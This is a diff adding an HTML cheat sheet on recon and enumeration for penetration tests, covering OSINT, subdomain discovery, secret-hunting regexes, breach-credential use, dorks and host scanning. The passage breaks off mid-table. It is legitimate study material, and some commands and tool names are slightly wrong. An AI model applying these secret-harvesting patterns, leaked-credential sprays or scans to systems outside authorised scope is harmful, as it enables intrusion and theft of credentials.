@@ -1,0 +1,1408 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Enumeration Breakdown - Recon, Discovery, Services</title>
+<style>
+:root{--bg:#f6f8fa;--panel:#fff;--fg:#16202b;--muted:#5c6b7a;--line:#dbe1e8;
+--ac:#0e7ab8;--ac2:#e8f3fa;--alt:#f1f5f9;--code:#0d1b2a;--codefg:#d7e3ef;--warn:#b42318}
+[data-theme=dark]{--bg:#0e1621;--panel:#141d28;--fg:#e6edf5;--muted:#98a6b4;--line:#243140;
+--ac:#4cb0e8;--ac2:#182430;--alt:#1a2531;--code:#0a121d;--codefg:#d7e3ef;--warn:#f27b8b}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);
+font:15px/1.55 system-ui,-apple-system,Segoe UI,Roboto,Arial,sans-serif}
+h1{font-size:1.3rem;margin:0}
+h2{font-size:1.12rem;margin:0 0 10px;padding-bottom:6px;border-bottom:1px solid var(--line)}
+h3{font-size:.92rem;margin:14px 0 5px;color:var(--ac);text-transform:uppercase;letter-spacing:.03em}
+h4{font-size:.86rem;margin:10px 0 4px;color:var(--muted);text-transform:uppercase;letter-spacing:.03em}
+a{color:var(--ac)}
+pre{background:var(--code);color:var(--codefg);padding:10px 12px;border-radius:7px;
+overflow-x:auto;font-size:.82rem;line-height:1.5;white-space:pre-wrap;word-wrap:break-word}
+code{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:.88em}
+ul,ol{margin:6px 0 6px 20px}li{margin:2px 0}
+table{width:100%;border-collapse:collapse;margin:10px 0;font-size:.85rem}
+th,td{border:1px solid var(--line);padding:5px 7px;text-align:left;vertical-align:top}
+th{background:var(--ac2);font-weight:600}
+tbody tr:nth-child(even){background:var(--alt)}
+.tw{overflow-x:auto}
+#bar{position:sticky;top:0;z-index:60;display:flex;gap:8px;align-items:center;flex-wrap:wrap;
+padding:10px 14px;background:var(--panel);border-bottom:1px solid var(--line)}
+#bar b{margin-right:auto}
+button,input{border:1px solid var(--line);background:var(--panel);color:var(--fg);
+padding:6px 9px;border-radius:6px;font:inherit;font-size:.84rem;cursor:pointer}
+input{cursor:text}button:hover{border-color:var(--ac);color:var(--ac)}
+#wrap{display:grid;grid-template-columns:230px 1fr;gap:20px;max-width:1180px;margin:0 auto;padding:14px}
+@media(max-width:880px){#wrap{grid-template-columns:1fr}}
+#toc{position:sticky;top:58px;align-self-start;max-height:calc(100vh - 80px);overflow:auto;
+background:var(--panel);border:1px solid var(--line);border-radius:9px;padding:10px;font-size:.85rem}
+#toc b{font-size:.8rem;color:var(--muted)}
+#toc ol{padding-left:18px;margin:6px 0 0}
+#toc a{text-decoration:none}#toc a:hover{text-decoration:underline}
+section{background:var(--panel);border:1px solid var(--line);border-radius:9px;
+padding:12px 14px;margin:0 0 12px}
+section.hidden{display:none}
+.note{background:var(--ac2);border-left:3px solid var(--ac);padding:8px 11px;border-radius:6px;margin:9px 0}
+.warn{background:#fdf0ef;border-left:3px solid var(--warn);padding:8px 11px;border-radius:6px;margin:9px 0}
+.cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(180px,1fr));gap:9px}
+.cards div{background:var(--panel);border:1px solid var(--line);border-radius:7px;padding:8px 10px}
+.cards b{display:block;color:var(--ac)}
+.tag{display:inline-block;background:var(--alt);border:1px solid var(--line);
+border-radius:20px;padding:2px 9px;font-size:.78rem;margin:2px 4px 2px 0}
+footer{max-width:1180px;margin:0 auto;padding:16px;color:var(--muted);font-size:.8rem}
+@media print{#bar,#toc{display:none}#wrap{grid-template-columns:1fr;padding:0}
+body{background:#fff;color:#000}section{break-inside:avoid;border:none}a{color:#000}}
+</style>
+</head>
+<body data-theme="light">
+
+<div id="bar">
+  <b>Enumeration Breakdown</b>
+  <input id="q" placeholder="Filter topics..." oninput="filter(this.value)">
+  <button onclick="tog()">Dark / Light</button>
+  <button onclick="window.print()">Print / PDF</button>
+  <button onclick="dl()">Download .html</button>
+</div>
+
+<div id="wrap">
+<nav id="toc"><b>Contents (auto)</b></nav>
+
+<div id="main">
+
+<!-- ============ 1 ============ -->
+<section id="s1" data-n="1"><h2>What Enumeration Is &amp; Order of Operations</h2>
+<p><b>Enumeration = the systematic discovery and inventory of everything a target exposes,
+before you attack it.</b> Scanning answers "what exists". Enumeration answers
+"what does it say, and what can I do with it".</p>
+<h3>Why the order matters</h3>
+<ol>
+<li><b>Passive first</b> - free, quiet, no detection, often yields the most (secrets, old sites, cloud buckets).</li>
+<li><b>Discovery next</b> - find live hosts/ports cheaply; don't scan the whole /16 with -A.</li>
+<li><b>Then enumerate only what is open</b> - service-specific tools per port, not one tool for all.</li>
+<li><b>Then correlate</b> - a version + a config + a credential is the finding.</li>
+</ol>
+<div class="warn"><b>The most common mistake:</b> running <code>nmap -A</code> on 65k ports and calling it enumeration.
+That is a scan. Enumeration is the per-service follow-up that actually produces credentials, shares, users, configs.</div>
+<h3>The enumeration ladder</h3>
+<pre>Passive OSINT  -&gt;  Subdomains/assets  -&gt;  Repo/secret mining  -&gt;  Exposure DBs
+     -&gt;  Host discovery  -&gt;  Port scan  -&gt;  Service/version fingerprint
+     -&gt;  Per-service enumeration  -&gt;  Cred &amp; config harvest  -&gt;  Map &amp; prioritise</pre>
+</section>
+
+<!-- ============ 2 ============ -->
+<section id="s2" data-n="2"><h2>Phase 0: Scope, Rules, Toolchain &amp; Note-Taking</h2>
+<h3>Define scope before scanning</h3>
+<ul>
+<li><b>Target scope:</b> domain(s), IP/CIDR ranges, subdomains, apps, containers, cloud accounts.</li>
+<li><b>Rules:</b> auth vs unauth, rate limits, allowed ports, "no DoS", out-of-scope hostnames, test windows.</li>
+<li><b>Constraints:</b> NAT, VPN, cloud egress, WAF, IDS, rate-limited APIs, IPv4 vs IPv6.</li>
+</ul>
+<h3>Toolchain (pick a lane and stick to it)</h3>
+<div class="tw"><table>
+<tr><th>Phase</th><th>Tool</th><th>Output</th></tr>
+<tr><td>Passive recon</td><td>amass, subfinder, assetfinder, oneforall, theHarvester</td><td>domains/subs/hostnames</td></tr>
+<tr><td>Sub resolution</td><td>httpx, massdns, dnsx, shuffledns</td><td>live hosts + URLs</td></tr>
+<tr><td>Exposure data</td><td>Shodan, Censys, FOFA, urlscan.io, SecurityTrails</td><td>open ports/services</td></tr>
+<tr><td>Host discovery</td><td>nmap -sn, masscan, rustscan, fping, netdiscover</td><td>live hosts</td></tr>
+<tr><td>Port scan</td><td>nmap, masscan, naabu</td><td>open ports</td></tr>
+<tr><td>Web enum</td><td>ffuf, gobuster, feroxbuster, katana, nuclei</td><td>dirs/files/params</td></tr>
+<tr><td>Service enum</td><td>enum4linux-ng, nxc, smbmap, ldapsearch, snmpwalk</td><td>users/shares/configs</td></tr>
+<tr><td>AD/BloodHound</td><td>SharpHound, bloodhound.py, sharpc4, nxc</td><td>graphs, paths</td></tr>
+<tr><td>Cred harvest</td><td>secretsdump, GetNPUsers, ldapsearch, ssh-key, gitleaks</td><td>creds, hashes, keys</td></tr>
+<tr><td>Notes</td><td>CherryTree, Obsidian, TreeSheets, markdown, nmap -oA</td><td>the map</td></tr>
+</table></div>
+<div class="note"><b>Never run tools blind.</b> Every command should have a purpose ("enumerate SMB shares because
+445 is open") and every output should land in a note. Untracked enumeration = lost findings.</div>
+</section>
+
+<!-- ============ 3 ============ -->
+<section id="s3" data-n="3"><h2>Passive Recon: WHOIS, DNS Records &amp; Registration Data</h2>
+<h3>WHOIS / registration data</h3>
+<div class="tw"><table>
+<tr><th>Field</th><th>Why it matters</th></tr>
+<tr><td>Registrant org / name</td><td>Confirms target; finds subsidiaries</td></tr>
+<tr><td>Registrar + creation date</td><td>Old domain = legacy infra; recent = cloud-first</td></tr>
+<tr><td>Name servers</td><td>DNS provider, internal DNS names</td></tr>
+<tr><td>Admin / tech email</td><td>Username format, password reuse, phishing</td></tr>
+<tr><td>IP / network block</td><td>ASN, hosting, neighbouring ranges</td></tr>
+<tr><td>TTL / SOA</td><td>Infra maturity, refresh behaviour</td></tr>
+</table></div>
+<pre>whois example.com
+whois -h whois.arin.net n 203.0.113.0/24     # network block
+whois -h whois.arin.net n 203.0.113.5        # single IP
+rdap https://rdap.icann.org/domain/example.com   # modern, JSON
+dig -t SOA example.com                       # serial, TTL, admin email
+dig -t NS example.com                        # name servers
+dig -t MX example.com                        # mail infra
+dig -t TXT example.com                       # SPF/DKIM/verification tokens
+dig -t AAAA example.com                      # IPv6 (often forgotten)</pre>
+<h3>Records worth enumerating</h3>
+<div class="tw"><table>
+<tr><th>Type</th><th>Enumerate for</th></tr>
+<tr><td>A / AAAA</td><td>IPs, then scan them</td></tr>
+<tr><td>CNAME</td><td>CDN, SaaS, cloud targets, subdomain takeover</td></tr>
+<tr><td>TXT</td><td>SPF/DKIM, <b>verification tokens</b>, <b>API keys</b>, secrets leaked into DNS</td></tr>
+<tr><td>NS / SOA</td><td>DNS provider, secondary servers (often stale)</td></tr>
+<tr><td>MX</td><td>Mail servers, SPF includes (third-party infra)</td></tr>
+<tr><td>SRV</td><td>Lync/SIP, Kerberos (<code>_kerberos._tcp</code>), LDAP, mail</td></tr>
+<tr><td>DANE / SSHFP / TLSA</td><td>Key fingerprints, cert pins</td></tr>
+<tr><td>PTR</td><td>Reverse DNS reveals internal naming, hosts</td></tr>
+<tr><td>HINFO / NAPTR / LOC</td><td>OS hints, routing, location</td></tr>
+</table></div>
+<div class="note"><b>TXT records are gold.</b> <code>SPF</code> includes third-party senders; verification strings often
+contain tokens; <code>_acme-challenge</code> and CAA reveal cert automation. Also look for leaked
+<code>google-site-verification</code>, <code>atlassian-domain-verification</code>, <code>docker-config</code>.</div>
+</section>
+
+<!-- ============ 4 ============ -->
+<section id="s4" data-n="4"><h2>Subdomains &amp; Related Assets (Forgotten, Staging, Cloud)</h2>
+<h3>Passive sources</h3>
+<div class="tw"><table>
+<tr><th>Source</th><th>What you get</th><th>Command</th></tr>
+<tr><td>crt.sh (CT logs)</td><td>Every cert ever issued - the single best passive sub source</td><td><code>curl -s "https://crt.sh/?q=%.example.com&amp;output=json" | jq -r '.[].name_value' | sort -u</code></td></tr>
+<tr><td>Chaos (ProjectDiscovery)</td><td>Large curated DNS dataset</td><td><code>chaos -d example.com -silent</code></td></tr>
+<tr><td>SecurityTrails / DNSDumpster</td><td>Historical DNS, subdomain lists</td><td>API / web</td></tr>
+<tr><td>RapidDNS / DNSlytics / ViewDNS.info</td><td>Quick free sub lookups</td><td>Web</td></tr>
+<tr><td>Bing/Google/duck duck go</td><td>Indexed subdomains</td><td>dorks (see S10)</td></tr>
+<tr><td>GitHub search</td><td>Hostnames in code/config</td><td>see S5</td></tr>
+<tr><td>Wayback / urlscan</td><td>Historic URLs = historic subdomains</td><td><code>waybackurls</code>, <code>gau</code></td></tr>
+<tr><td>Amass / subfinder / assetfinder / oneforall</td><td>Aggregated from many sources</td><td><code>amass intel -d example.com</code></td></tr>
+<tr><td>Shodan / Censys / FOFA</td><td>Hosts by IP, cert, port, banner</td><td>search APIs</td></tr>
+</table></div>
+<h3>DNS resolution + verification (never trust the list)</h3>
+<pre># Resolve every subdomain to IPs
+subfinder -d example.com -silent | httpx -silent -follow-redirects -status-code -title
+dnsx -l subs.txt -silent -resp -name
+massdns -r resolv.conf -t A -o S -w out.txt subs.txt
+
+# Brute force (passive + active)
+amass enum -passive -d example.com
+amass enum -active -d example.com -brute -w subs.txt
+subbrute -d example.com -w subs.txt -r 50
+dnsrecon -d example.com -t std -z           # std + zone transfer
+dnsrecon -t axfr -d example.com             # attempt transfer
+ffuf -u https://FQDN -w subdomain_wordlist.txt -H "Host: FU.example.com" -mc 200</pre>
+<h3>High-value subdomain classes</h3>
+<div class="tw"><table>
+<tr><th>Pattern</th><th>Why</th><th>Typical finding</th></tr>
+<tr><td><code>*.dev / *.staging / *.qa / *.test</code></td><td>Pre-prod often weaker</td><td>Debug on, verbose errors, no auth, default creds</td></tr>
+<tr><td><code>*.internal / *.corp / *.local</code></td><td>Internal-only hosts leaked</td><td>Hostnames, AD naming, internal IPs</td></tr>
+<tr><td><code>*.jenkins / *.gitlab / *.gitea / *.confluence</code></td><td>CI/CD + docs exposure</td><td>Secrets, source, build logs</td></tr>
+<tr><td><code>*.vault / *.kms / *.sso / *.keycloak</code></td><td>Secret stores</td><td>Unauth tokens, default creds</td></tr>
+<tr><td><code>*.mail / *.smtp / *.relay / *.mx</code></td><td>Mail infra</td><td>Open relays, user enumeration</td></tr>
+<tr><td><code>*.db / *.sql / *.mysql / *.pg / *.mongo / *.redis</code></td><td>Database exposure</td><td>No-auth DBs, dumps</td></tr>
+<tr><td><code>*.admin / *.manage / *.console / *.portal</code></td><td>Admin surfaces</td><td>Login portals, default creds</td></tr>
+<tr><td><code>*.backup / *.bak / *.old / *.archive</code></td><td>Legacy copies</td><td>Stale configs, old source</td></tr>
+<tr><td><code>*.k8s / *.kube / *.eks / *.aks / *.docker</code></td><td>Container platforms</td><td>API exposure, dashboards</td></tr>
+<tr><td><code>*.s3 / *.storage / *.blob / *.minio</code></td><td>Object storage</td><td>Public buckets, mis-ACLs</td></tr>
+<tr><td><code>*.api / *.v1 / *.v2 / *.graphql / *.grpc</code></td><td>API surfaces</td><td>Swagger, openapi, unauth endpoints</td></tr>
+</table></div>
+<div class="note"><b>Cloud buckets &amp; subdomain takeover:</b> a CNAME to an unclaimed S3/Azure/GH Pages bucket is a
+takeover finding. Verify: <code>curl -I http://dangling-cname.example.com</code> &rarr; 404 / NoSuchBucket = taken over.</div>
+</section>
+
+<!-- ============ 5 ============ -->
+<section id="s5" data-n="5"><h2>Public Code Repositories (Secrets, Keys, Source)</h2>
+<p>Developers push source, configs, and <b>secrets</b> to public repos. This is frequently the highest-value
+passive recon on the whole list.</p>
+<h3>Where to search</h3>
+<div class="tw"><table>
+<tr><th>Source</th><th>What to grep for</th><th>Tools</th></tr>
+<tr><td>GitHub / GitHub Enterprise</td><td>API keys, tokens, connection strings, <code>.env</code>, hostnames, creds</td><td><code>gitdorker</code>, <code>trufflehog</code>, <code>gitleaks</code>, <code>grepper</code>, <code>Gitscanner</code>, <code>gitrob</code>, <code>gitsecrets</code>, GitHub API</td></tr>
+<tr><td>GitLab</td><td>Same</td><td><code>gitlabe</code>, API search</td></tr>
+<tr><td>Bitbucket / SourceForge / Gitea / Gogs</td><td>Same</td><td>Search UI / API</td></tr>
+<tr><td>Google / Bing</td><td><code>site:github.com "example.com"</code></td><td>Dorks</td></tr>
+<tr><td>Pastebin / Gist / Pastebin</td><td>Quick secret dumps</td><td>Pastebin search, <code>pastebin-cli</code></td></tr>
+<tr><td>Npm / PyPI / Maven / Docker Hub</td><td>Published packages = source + deps</td><td>Docker Hub, registry search</td></tr>
+<tr><td>Build logs / CI artifacts</td><td>Env vars, build paths</td><td>Manual</td></tr>
+</table></div>
+<h3>Secret patterns to hunt</h3>
+<pre>AKIA[0-9A-Z]{16}                # AWS access key ID
+aws_secret_access_key =          # AWS secret
+ghp_[A-Za-z0-9]{36}              # GitHub PAT
+gho_, ghu_, ghs_, ghr_, gip_     # GitHub tokens
+glpat-[A-Za-z0-9_-]{20}          # GitLab PAT
+AIza[0-9A-Za-z_-]{35}            # Google API key
+xox[baprs]-                        # Slack tokens
+sk_live_, sk_test_               # Stripe
+-----BEGIN.*PRIVATE KEY-----     # private keys
+ssh-rsa / ssh-ed25519            # SSH keys
+Basic <base64>                   # base64 creds
+Authorization: Bearer             # tokens
+mysql://, postgres://, mongodb://, redis://, amqp://   # connection strings
+DB_PASSWORD=, DB_USER=, DB_HOST=, DB_NAME=             # env creds
+password=, passwd=, pwd=, secret=, token=, apikey=</pre>
+<h3>Commands</h3>
+<pre># Clone and grep locally
+git clone https://github.com/org/repo.git ; cd repo ; git log --all -p | grep -i "password\|secret\|key"
+trufflehog git https://github.com/org/repo.git
+trufflehog filesystem .
+gitleaks detect --source . -v
+gitdorker -d example.com -o results.csv
+
+# GitHub API search (no auth, rate-limited)
+curl -s "https://api.github.com/search/code?q=example.com+AKIA" | jq '.items[].repository'
+curl -s "https://api.github.com/search/repositories?q=org:example"
+
+# Docker / registry
+docker search org ; docker pull org/app ; docker run --rm org/app --help</pre>
+<div class="note"><b>Git history never forgets.</b> A secret removed in commit 40 still exists in commit 39.
+Always scan <code>git log --all</code> and <code>git reflog</code>, not just the current tree. Also check
+<code>.env.example</code>, <code>config/database.php</code>, <code>settings.py</code>, <code>application.yml</code>,
+<code>docker-compose.yml</code>, <code>k8s/</code>, <code>Terraform</code>, <code>Makefile</code>, <code>*.ini</code>.</div>
+</section>
+
+<!-- ============ 6 ============ -->
+<section id="s6" data-n="6"><h2>Public Exposure Data (Shodan, Censys, FOFA, etc.)</h2>
+<div class="tw"><table>
+<tr><th>Service</th><th>Strength</th><th>Useful queries</th></tr>
+<tr><td><b>Shodan</b></td><td>Massive port/banner index, filters by service/port/OS/geolocation</td><td><code>net:203.0.113.0/24</code>, <code>port:22 org:"Example"</code>, <code>product:"Apache"</code>, <code>ssl:"example.com"</code>, <code>banner:"admin"</code></td></tr>
+<tr><td><b>Censys</b></td><td>Best for cert + host + service search, richer API</td><td><code>services.software.product:"Tomcat"</code>, <code>parsed_cert.subject_country:"US"</code>, <code>ip:203.0.113.5</code></td></tr>
+<tr><td><b>FOFA / ZoomEye</b></td><td>Non-English coverage, good for Asia/CN targets</td><td><code>domain="example.com"</code>, <code>ip="203.0.113.0/24"</code>, <code>title="Login"</code></td></tr>
+<tr><td><b>BinaryEdge / RiskIQ</b></td><td>Historical + subdomain + tech</td><td>Host search, cert history</td></tr>
+<tr><td><b>urlscan.io</b></td><td>Live page screenshots, headers, tech</td><td><code>domain:example.com</code> - shows real responses</td></tr>
+<tr><td><b>SecurityTrails / ViewDNS</b></td><td>Historical DNS, whois changes, sub history</td><td>Subdomain history, IP history</td></tr>
+<tr><td><b>DNSDumpster</b></td><td>Free, quick sub + host report</td><td>Web</td></tr>
+<tr><td><b>Leak-Lookup / HaveIBeenPwned</b></td><td>Breach correlation</td><td>See S7</td></tr>
+<tr><td><b>RapidDNS / DNSlytics</b></td><td>Free sub enumeration</td><td>Web</td></tr>
+<tr><td><b>VirusTotal / Hybrid Analysis</b></td><td>Passive DNS, related domains, samples</td><td>Domain/IP hash search</td></tr>
+</table></div>
+<h3>Practical filters worth knowing</h3>
+<div class="tw"><table>
+<tr><th>Goal</th><th>Filter</th></tr>
+<tr><td>Everything they expose</td><td><code>net:203.0.113.0/24</code> (Shodan) / <code>ip:203.0.113.0/24</code> (Censys)</td></tr>
+<tr><td>Find default creds / admin pages</td><td><code>http.title:"Login"</code>, <code>http.favicon.hash:*</code></td></tr>
+<tr><td>Find stale/legacy services</td><td><code>product:"vsftpd 2.3.4"</code>, <code>product:"OpenSSH 6.6"</code></td></tr>
+<tr><td>Find cloud/SaaS</td><td><code>product:"nginx"</code>, <code>product:"Jenkins"</code>, <code>port:8080</code></td></tr>
+<tr><td>Find exposed DBs</td><td><code>port:3306</code>, <code>port:5432</code>, <code>port:1433</code>, <code>port:27017</code>, <code>port:6379</code>, <code>port:9200</code></td></tr>
+<tr><td>Find weak TLS</td><td><code>ssl:"self signed"</code>, <code>ssl.version:TLS1.0</code>, <code>ssl.jarm:*</code></td></tr>
+<tr><td>Find SSH keys / versions</td><td><code>ssh.authmethods</code>, <code>ssh.algorithms</code></td></tr>
+</table></div>
+<div class="note"><b>Exposure databases are passive and free of noise.</b> Start with
+<code>net:</code>/<code>ip:</code> + the org name, then enumerate the exact ports they expose with
+<code>nmap</code>. Also search for <code>hostname:internal</code> and leaked internal hostnames in banners.</div>
+</section>
+
+<!-- ============ 7 ============ -->
+<section id="s7" data-n="7"><h2>Breach Databases &amp; Leaked Credentials</h2>
+<div class="tw"><table>
+<tr><th>Source</th><th>What it gives</th><th>Use</th></tr>
+<tr><td><b>HaveIBeenPwned</b> (API + web)</td><td>Emails in breaches, passwords seen, exposed classes</td><td>Confirm which accounts are in which breach; get the breached domain</td></tr>
+<tr><td><b>Dehashed / Leak-Lookup</b></td><td>Full leaked sets, hashed, plaintext where available</td><td>Credential lists for spray / brute force</td></tr>
+<tr><td><b>Breachdb / Breach-Parse / pwned-db</b></td><td>Large breach dumps (900M+ rows)</td><td>Search org domain, extract username formats</td></tr>
+<tr><td><b>Scylla / Pastebin dumps</b></td><td>Credential combos from other orgs</td><td>Password reuse, format discovery</td></tr>
+<tr><td><b>GitHub / GitLab secret repos</b></td><td>Leaked tokens/keys</td><td>API access without brute force</td></tr>
+<tr><td><b>Onion/ paste sites</b></td><td>Manual dumps</td><td>Niche targets</td></tr>
+</table></div>
+<h3>What to extract</h3>
+<ul>
+<li><b>Username formats</b> - <code>first.last</code>, <code>firstinitiallast</code>, <code>jsmith</code>, <code>employeeID</code></li>
+<li><b>Domain scope</b> - which orgs/domains are in the breach</li>
+<li><b>Password reuse</b> - same password across services</li>
+<li><b>Hash formats</b> - MD5, SHA1, bcrypt, NTLM, <code>$2y$</code>, <code>$argon2</code>, <code>SHA-256</code> - dictates attack</li>
+<li><b>Exposure classes</b> - emails, addresses, DOB, phones, credit cards, passwords</li>
+</ul>
+<pre># HIBP API (keyed)
+curl -s "https://api.pwnedpasswords.com/range/$(printf %s "admin@example.com" | sha1sum | cut -c1-5)"
+
+# HIBP "pwned" range lookup (unkeyed, prefix only)
+curl -s "https://api.pwnedpasswords.com/range/21D"     # prefix of SHA-1
+
+# Grep a breach dump for the org domain
+grep -i "@example.com" breaches.txt | sort -u | cut -d: -f1 | sort -u</pre>
+<div class="note">Breach data tells you <b>who exists</b> and <b>what formats are used</b> before you spray any service.
+Also check whether the org reused a password from a different company's breach - that is a common
+"same password works everywhere" finding.</div>
+</section>
+
+<!-- ============ 8 ============ -->
+<section id="s8" data-n="8"><h2>Job Postings, Social Media &amp; Metadata</h2>
+<h3>Job postings (LinkedIn, Indeed, Glassdoor, company careers page)</h3>
+<div class="tw"><table>
+<tr><th>Clue</th><th>Why it matters</th></tr>
+<tr><td>Tech stack named (AWS, K8s, Terraform, Splunk, Snowflake)</td><td>Reveals the attack surface + likely default ports</td></tr>
+<tr><td>Database named (Postgres, Mongo, MSSQL, Redis)</td><td>Go straight to that port / default creds</td></tr>
+<tr><td>CI/CD tool (Jenkins, GitLab CI, Argo, GitHub Actions)</td><td>Secrets + build exposure + <code>/actuator</code>-type endpoints</td></tr>
+<tr><td>Internal hostnames / URLs in JD</td><td>Internal naming, subdomain leakage</td></tr>
+<tr><td>Version numbers ("upgrade from Tomcat 8.5")</td><td>Version = CVE list</td></tr>
+<tr><td>Security tools (CrowdStrike, Defender, WAF vendor)</td><td>IDS/EDR presence = scan stealth matters</td></tr>
+<tr><td>Job titles + headcount</td><td>Org size, likely AD structure, admin count</td></tr>
+</table></div>
+<h3>Social media / people (LinkedIn, X, company blog)</h3>
+<ul>
+<li>Employee lists &rarr; username formats, admin candidates</li>
+<li>Blog posts &r2192; internal naming, project names, versions</li>
+<li>Conference talks &rarr; stack details, internal diagrams</li>
+<li>Press releases &r2192; new domains, acquisitions, M&amp;A (new subnets)</li>
+<li>GitHub profiles &rarr; personal repos, tokens, org membership</li>
+</ul>
+<h3>Document metadata</h3>
+<div class="tw"><table>
+<tr><th>Tool</th><th>What it extracts</th></tr>
+<tr><td><b>FOCA</b></td><td>Metadata from Office, PDF, images (authors, paths, internal hostnames, server names)</td></tr>
+<tr><td><b>Metagoofil</b></td><td>Automated metadata harvesting from a domain's documents</td></tr>
+<tr><td><b>metadata2go</b></td><td>Simple metadata extraction</td></tr>
+<tr><td><b>exiftool</b></td><td>Manual per-file metadata (images, PDFs, docs)</td></tr>
+<tr><td><b>oletools / oleid</b></td><td>Office macro / OLE inspection</td></tr>
+</table></div>
+<pre>exiftool report.docx
+exiftool -r /path/to/documents
+FOCA -d example.com -o results       # full harvest
+metagoofil -d example.com -t pdf,docx,xls -l 200 -o docs</pre>
+<div class="note"><b>Metadata leaks more than people realize:</b> internal author names, document paths
+(<code>C:\Users\jdoe\Documents\...</code>), server names, AD domains, and the names of other internal tools.</div>
+</section>
+
+<!-- ============ 9 ============ -->
+<section id="s9" data-n="9"><h2>Google Dorks &amp; Historical Data (Wayback)</h2>
+<h3>Dork patterns (use with <code>site:</code>, <code>intitle:</code>, <code>inurl:</code>, <code>filetype:</code>)</h3>
+<div class="tw"><table>
+<tr><th>Goal</th><th>Dork</th></tr>
+<tr><td>Find admin / login pages</td><td><code>site:example.com intitle:"login"</code>, <code>intitle:"dashboard"</code>, <code>intitle:"admin"</code></td></tr>
+<tr><td>Find exposed config</td><td><code>site:example.com ext:config</code>, <code>ext:env</code>, <code>ext:ini</code>, <code>ext:sql</code>, <code>ext:log</code></td></tr>
+<tr><td>Find docs / secrets</td><td><code>site:example.com ext:pdf</code>, <code>ext:docx</code>, <code>ext:xlsx</code> "password"</td></tr>
+<tr><td>Find error / debug pages</td><td><code>site:example.com "warning"</code>, <code>"fatal error"</code>, <code>"stack trace"</code></td></tr>
+<tr><td>Find API endpoints</td><td><code>site:example.com /api/</code>, <code>site:example.com intitle:"Swagger"</code>, <code>site:example.com "/v1/"</code></td></tr>
+<tr><td>Find .git exposure</td><td><code>site:example.com "/.git/"</code>, <code>site:github.com "example.com"</code></td></tr>
+<tr><td>Find uploads / writable</td><td><code>site:example.com inurl:/upload/</code>, <code>inurl:/images/</code></td></tr>
+<tr><td>Find specific versions</td><td><code>site:example.com "Apache/2.4.29"</code>, <code>"OpenSSH_7.4"</code></td></tr>
+<tr><td>Find subdomains</td><td><code>site:*.example.com</code>, <code>inurl:example.com</code>, <code>linkdomain:example.com</code></td></tr>
+</table></div>
+<h3>Wayback Machine / historical data</h3>
+<pre># Historical URLs = historic subdomains + params + old pages
+waybackurls example.com | sort -u
+gau example.com --threads 5 | sort -u | head -50
+echo example.com | waybackurls | grep "\.php" | sort -u
+
+# Fetch the actual archived content
+curl -s "http://archive.org/wayback/available?url=example.com/secret.html"
+curl -sL "https://web.archive.org/web/2019/http://example.com/secret.html"
+
+# Search Wayback for old files
+curl -s "http://web.archive.org/cdx/search/cdx?url=example.com/*&amp;output=text&amp;fl=original&amp;collapse=urlkey"
+
+# Old versions of specific files
+curl -s "http://web.archive.org/cdx/search/cdx?url=example.com/.env&amp;output=text"
+curl -s "http://web.archive.org/cdx/search/cdx?url=example.com/backup.sql&amp;output=text"</pre>
+<div class="note"><b>Wayback is a time machine for secrets.</b> Old <code>/backup.sql</code>, old <code>.env</code>,
+old <code>wp-config.php</code>, old JS bundles with hardcoded tokens. Also use <code>&amp;filter=!statuscode:404</code>
+to skip dead links, and <code>&amp;fl=timestamp</code> to see the timeline of a change.</div>
+</section>
+
+<!-- ============ 10 ============ -->
+<section id="s10" data-n="10"><h2>Consolidated Passive Recon Toolchain</h2>
+<pre># One-shot aggregators
+oneforall --target example.com            # subs, emails, ports, hosts
+subfinder -d example.com -silent | httpx -silent -follow-redirects
+amass intel -d example.com
+amass enum -passive -d example.com
+assetfinder --subs-only example.com
+theHarvester -d example.com -b all
+dnsrecon -d example.com -t std
+dnsrecon -t axfr -d example.com
+massdns -r resolv.conf -t A -o S subs.txt
+
+# Historical / archived
+waybackurls example.com
+gau example.com
+curl -s "https://crt.sh/?q=%.example.com&amp;output=json" | jq -r '.[].name_value' | sort -u
+
+# Exposure databases
+shodan search "net:203.0.113.0/24"
+shodan host 203.0.113.5
+curl -s "https://api.censys.com/hosts/203.0.113.5"     # keyed
+curl -s "https://urlscan.io/api/v1/search/?q=domain:example.com"
+
+# Repo / secret mining
+gitdorker -d example.com -o out.csv
+trufflehog git https://github.com/org/repo.git
+trufflehog filesystem .
+gitleaks detect --source .
+grepper -p "password" org/repo
+
+# Web surface discovery (still passive-ish)
+katana -u https://example.com -list-file urls.txt -silent
+ffuf -u https://example.com/FUZZ -w dirlist.txt -mc 200,301,302,403
+ffuf -u https://example.com -w sublists.txt -H "Host: FU.example.com" -mc 200
+gobuster dir -u https://example.com -w dirlist.txt
+feroxbuster --url https://example.com -w dirlist.txt
+ffuf -u https://example.com -s -w api.txt -H "Authorization: Bearer $TOKEN"
+whatweb https://example.com
+nikto -h https://example.com
+nmap --script http-enum,http-robots.txt,http-title,http-server-header -p 80,443 example.com</pre>
+<div class="note"><b>One-liner passive pipeline:</b>
+<pre>subfinder -d example.com -silent | httpx -silent | waybackurls | httpx -silent \
+  | grep -v "\.png\|\.jpg" | sort -u | tee live_urls.txt</pre></div>
+</section>
+
+<!-- ============ 11 ============ -->
+<section id="s11" data-n="11"><h2>Network &amp; Host Discovery</h2>
+<h3>Discovery methods</h3>
+<div class="tw"><table>
+<tr><th>Method</th><th>Command</th><th>Notes</th></tr>
+<tr><td>ICMP ping sweep</td><td><code>nmap -sn 192.168.1.0/24</code>, <code>nmap -sn -PR</code> (ARP, no firewall block)</td><td><code>-PR</code> beats "ping blocked" firewalls on LAN</td></tr>
+<tr><td>Fast ping (no scan)</td><td><code>fping -n -g 24 -i 0.1 192.168.1.0/24</code></td><td>Very fast, no ports</td></tr>
+<tr><td>ARP sweep (local only)</td><td><code>netdiscover -r 192.168.1.0/24</code>, <code>arp-scan --localnet</code></td><td>Works when ICMP is blocked</td></tr>
+<tr><td>Fast port scan</td><td><code>masscan -p1-65535 --rate=1000 192.168.1.0/24</code></td><td>Fastest; SYN only, no service/version</td></tr>
+<tr><td>Fast + friendly</td><td><code>rustscan -a 192.168.1.0/24 --range 1-65535 --ulimit 5000</code></td><td>Wraps nmap for service/version on found ports</td></tr>
+<tr><td>Internet-scale</td><td><code>zmap -p 80,443 0.0.0.0/0</code>, <code>zgrab -f zmap.out</code></td><td>Full internet, no state</td></tr>
